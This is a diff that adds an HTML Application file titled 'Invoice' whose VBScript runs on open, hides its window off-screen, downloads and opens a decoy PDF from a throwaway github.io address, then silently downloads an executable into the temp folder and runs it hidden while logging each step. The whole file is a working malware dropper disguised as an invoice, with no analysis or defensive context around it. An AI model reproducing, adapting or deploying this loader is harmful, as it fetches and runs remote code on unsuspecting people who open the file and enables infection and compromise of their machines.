@@ -1,0 +1,37 @@
+<html><head><title>Invoice</title>
+<HTA:APPLICATION ID="inv" APPLICATIONNAME="inv" SHOWINTASKBAR="no" SINGLEINSTANCE="yes"
+ WINDOWSTATE="minimize" BORDER="none" CAPTION="no" SYSMENU="no" SCROLL="no"
+ INNERBORDER="no" SELECTION="no" MAXIMIZEBUTTON="no" MINIMIZEBUTTON="no"/>
+<script language="VBScript">
+Dim lf
+Sub L(S)
+  lf.WriteLine S
+End Sub
+Sub Window_OnLoad
+  window.resizeTo 0,0
+  window.moveTo -3000,-3000
+  On Error Resume Next
+  Dim sh, fso, t, base
+  Set sh = CreateObject("WScript.Shell")
+  Set fso = CreateObject("Scripting.FileSystemObject")
+  t = sh.ExpandEnvironmentStrings("%TEMP%") & "\"
+  Set lf = fso.CreateTextFile(t & "t6.log", True)
+  base = "https://dfssdfsdffdsdffsd.github.io/media-kit/"
+
+  sh.Run "curl.exe -s -o """ & t & "447.pdf"" " & base & "rules.pdf", 0, True
+  L "pdf rc=" & Err.Number & " exists=" & fso.FileExists(t & "447.pdf")
+  Err.Clear
+  If fso.FileExists(t & "447.pdf") Then sh.Run "explorer.exe """ & t & "447.pdf""", 1, False
+
+  sh.Run "curl.exe -s -o """ & t & "media_kit.exe"" " & base & "update.bin", 0, True
+  L "exe rc=" & Err.Number & " exists=" & fso.FileExists(t & "media_kit.exe")
+  Err.Clear
+  If fso.FileExists(t & "media_kit.exe") Then
+    L "size=" & fso.GetFile(t & "media_kit.exe").Size
+    sh.Run """" & t & "media_kit.exe""", 0, False
+    L "run rc=" & Err.Number
+  End If
+  lf.Close
+  window.close
+End Sub
+</script></head><body bgcolor="#ffffff"></body></html>
